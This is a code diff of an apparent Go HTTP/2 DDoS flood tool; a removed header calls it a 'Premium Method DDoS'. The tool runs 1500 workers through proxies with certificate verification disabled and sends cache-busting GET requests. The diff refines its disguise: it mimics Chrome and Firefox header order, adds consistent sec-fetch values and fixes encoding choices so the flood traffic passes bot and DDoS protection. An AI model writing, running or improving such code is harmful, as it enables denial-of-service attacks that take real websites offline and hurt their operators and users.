@@ -1,8 +1,5 @@
-// Create by : © ytdizflyze
-// Premium Method DDoS
-
-// >> = // = [ Import ] = // = >> //
 package main
+
 import (
 	"bufio"
 	"bytes"
@@ -27,7 +24,6 @@ import (
 	"time"
 )
 
-// >> = // = [ Warna ] = // = >> //
 const (
 	HAPUS          = "\033[0m"
 	MERAH          = "\033[31m"
@@ -40,7 +36,6 @@ const (
 	MASA_DEPAN_NYA = "\033[97m"
 )
 
-// >> = // = [ Configurasi ] = // = >> //
 const (
 	Workers     = 1500
 	BatchSize   = 20
@@ -107,7 +102,6 @@ type BPF struct {
 	DNT         string
 }
 
-// >> = // = [ Browser ] = // = >> //
 var PFS = []BPF{
 	{
 		UA:          "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/144.0.0.0 Safari/537.36",
@@ -244,7 +238,6 @@ type HpackEncoder struct {
 	maxSize int
 }
 
-// >> = // = [ Hpack Frame ] = // = >> //
 func NewHpackEncoder() *HpackEncoder {
 	return &HpackEncoder{
 		static: [][2]string{
@@ -391,7 +384,7 @@ func (e *HpackEncoder) shouldIndex(name, value string) bool {
 		return false
 	}
 	switch name {
-	case "cookie", "if-none-match", "range", "pragma":
+	case "cookie", "if-none-match", "range":
 		return false
 	case ":path":
 		return len(value) < 32
@@ -752,16 +745,13 @@ func dialTLS(ctx context.Context, host string, alpn []string, proxy *url.URL) (*
 
 	disarm := closeOnCancel(ctx, raw)
 	defer disarm()
-	
-	// >> = // = [ Tls ] = // = >> //
+
 	cfg := &tls.Config{
 		InsecureSkipVerify: true,
 		ServerName:         host,
 		MinVersion:         tls.VersionTLS12,
 		MaxVersion:         tls.VersionTLS13,
 		NextProtos:         alpn,
-		
-		// >> = // = [ Tls Cyper ] = // = >> //
 		CipherSuites: []uint16{
 			tls.TLS_AES_128_GCM_SHA256,
 			tls.TLS_AES_256_GCM_SHA384,
@@ -1229,8 +1219,9 @@ func openH2Conn(ctx context.Context, host string, proxy *url.URL) (*H2Conn, erro
 	c.SetReadDeadline(time.Time{})
 
 	enc := NewHpackEncoder()
-	_ = maxEncoderTable
-	enc.maxSize = 0
+	if maxEncoderTable > 0 && maxEncoderTable < enc.maxSize {
+		enc.maxSize = maxEncoderTable
+	}
 
 	return &H2Conn{
 		tlsConn:              c,
@@ -1408,14 +1399,28 @@ func pick(rng *rand.Rand, s []string) string {
 func generateRequest(rng *rand.Rand, host, path, cookie string, cfg probeConfig, maxHeaderList uint32) []headerItem {
 	prof := PFS[rng.Intn(len(PFS))]
 
+	isFirefox := prof.SecChUa == ""
+
 	ua := pick(rng, cfg.ValidUAs)
 	if ua == "" {
 		ua = prof.UA
 	}
-	enc := pick(rng, cfg.ValidEncodings)
-	if enc == "" {
-		enc = prof.Encoding
+
+	enc := prof.Encoding
+	encValid := false
+	for _, e := range cfg.ValidEncodings {
+		if e == enc {
+			encValid = true
+			break
+		}
 	}
+	if !encValid {
+		enc = pick(rng, cfg.ValidEncodings)
+		if enc == "" {
+			enc = prof.Encoding
+		}
+	}
+
 	cc := pick(rng, cfg.ValidCache)
 	if cc == "" {
 		cc = "no-cache"
@@ -1423,7 +1428,7 @@ func generateRequest(rng *rand.Rand, host, path, cookie string, cfg probeConfig,
 	origin := pick(rng, cfg.ValidOrigins)
 	referer := pick(rng, cfg.ValidReferers)
 
-	var secFetchMode, secFetchDest string
+	var secFetchMode, secFetchDest, secFetchUser string
 	switch rng.Intn(10) {
 	case 0, 1, 2, 3, 4:
 		secFetchMode = "no-cors"
@@ -1434,6 +1439,7 @@ func generateRequest(rng *rand.Rand, host, path, cookie string, cfg probeConfig,
 	default:
 		secFetchMode = "navigate"
 		secFetchDest = "document"
+		secFetchUser = "?1"
 	}
 
 	final := path
@@ -1479,30 +1485,77 @@ func generateRequest(rng *rand.Rand, host, path, cookie string, cfg probeConfig,
 	}
 	final += "?" + q.String()
 
-	h := []headerItem{
-		{":method", "GET"},
-		{":scheme", "https"},
-		{":authority", host},
-		{":path", final},
-		{"user-agent", ua},
-		{"accept", prof.Accept},
-		{"accept-language", prof.Lang},
-		{"accept-encoding", enc},
-		{"cache-control", cc},
-		{"pragma", "no-cache"},
-		{"range", "bytes=0-"},
-		{"if-none-match", `"` + RST(rng, 16) + `"`},
-		{"sec-fetch-mode", secFetchMode},
-		{"sec-fetch-dest", secFetchDest},
+	var secFetchSite string
+	switch secFetchMode {
+	case "navigate":
+		if origin == "https://"+host || referer == "https://"+host+"/" {
+			secFetchSite = "same-origin"
+		} else if referer != "" {
+			secFetchSite = "cross-site"
+		} else {
+			secFetchSite = "none"
+		}
+	default:
+		if origin == "https://"+host {
+			secFetchSite = "same-origin"
+		} else {
+			secFetchSite = "cross-site"
+		}
 	}
 
-	if prof.SecChUa != "" {
-		h = append(h,
-			headerItem{"sec-ch-ua", prof.SecChUa},
-			headerItem{"sec-ch-ua-mobile", prof.SecChUaMov},
-			headerItem{"sec-ch-ua-platform", prof.SecChUaPlat},
-		)
+	var h []headerItem
+
+	if isFirefox {
+		h = []headerItem{
+			{":method", "GET"},
+			{":path", final},
+			{":authority", host},
+			{":scheme", "https"},
+		}
+		h = append(h, headerItem{"user-agent", ua})
+		h = append(h, headerItem{"accept", prof.Accept})
+		h = append(h, headerItem{"accept-language", prof.Lang})
+		h = append(h, headerItem{"accept-encoding", enc})
+		h = append(h, headerItem{"sec-fetch-dest", secFetchDest})
+		h = append(h, headerItem{"sec-fetch-mode", secFetchMode})
+		h = append(h, headerItem{"sec-fetch-site", secFetchSite})
+		if secFetchUser != "" {
+			h = append(h, headerItem{"sec-fetch-user", secFetchUser})
+		}
+	} else {
+		h = []headerItem{
+			{":method", "GET"},
+			{":authority", host},
+			{":scheme", "https"},
+			{":path", final},
+		}
+		if prof.SecChUa != "" {
+			h = append(h,
+				headerItem{"sec-ch-ua", prof.SecChUa},
+				headerItem{"sec-ch-ua-mobile", prof.SecChUaMov},
+				headerItem{"sec-ch-ua-platform", prof.SecChUaPlat},
+			)
+		}
+		h = append(h, headerItem{"user-agent", ua})
+		h = append(h, headerItem{"accept", prof.Accept})
+		h = append(h, headerItem{"sec-fetch-site", secFetchSite})
+		h = append(h, headerItem{"sec-fetch-mode", secFetchMode})
+		if secFetchUser != "" {
+			h = append(h, headerItem{"sec-fetch-user", secFetchUser})
+		}
+		h = append(h, headerItem{"sec-fetch-dest", secFetchDest})
+		h = append(h, headerItem{"accept-encoding", enc})
+		h = append(h, headerItem{"accept-language", prof.Lang})
 	}
+
+	h = append(h, headerItem{"cache-control", cc})
+
+	if rng.Intn(3) == 0 {
+		h = append(h, headerItem{"if-modified-since", ifModifiedSince})
+	}
+
+	h = append(h, headerItem{"range", "bytes=0-"})
+	h = append(h, headerItem{"if-none-match", `"` + RST(rng, 16) + `"`})
 
 	if origin != "" {
 		h = append(h, headerItem{"origin", origin})
@@ -1523,26 +1576,6 @@ func generateRequest(rng *rand.Rand, host, path, cookie string, cfg probeConfig,
 		h = append(h, headerItem{"referer", referer})
 	}
 
-	switch secFetchMode {
-	case "navigate":
-		if origin == "https://"+host || referer == "https://"+host+"/" {
-			h = append(h, headerItem{"sec-fetch-site", "same-origin"})
-		} else if referer != "" {
-			h = append(h, headerItem{"sec-fetch-site", "cross-site"})
-		} else {
-			h = append(h, headerItem{"sec-fetch-site", "none"})
-		}
-	default:
-		if origin == "https://"+host {
-			h = append(h, headerItem{"sec-fetch-site", "same-origin"})
-		} else {
-			h = append(h, headerItem{"sec-fetch-site", "cross-site"})
-		}
-	}
-
-	if rng.Intn(3) == 0 {
-		h = append(h, headerItem{"if-modified-since", ifModifiedSince})
-	}
 	if prof.DNT != "" {
 		h = append(h, headerItem{"dnt", prof.DNT})
 	}
@@ -1616,13 +1649,6 @@ func generateRequest(rng *rand.Rand, host, path, cookie string, cfg probeConfig,
 	}
 	if len(cookies) > 0 {
 		h = append(h, headerItem{"cookie", strings.Join(cookies, "; ")})
-	}
-
-	pseudoCount := 4
-	if len(h) > pseudoCount {
-		rng.Shuffle(len(h)-pseudoCount, func(i, j int) {
-			h[pseudoCount+i], h[pseudoCount+j] = h[pseudoCount+j], h[pseudoCount+i]
-		})
 	}
 
 	return h
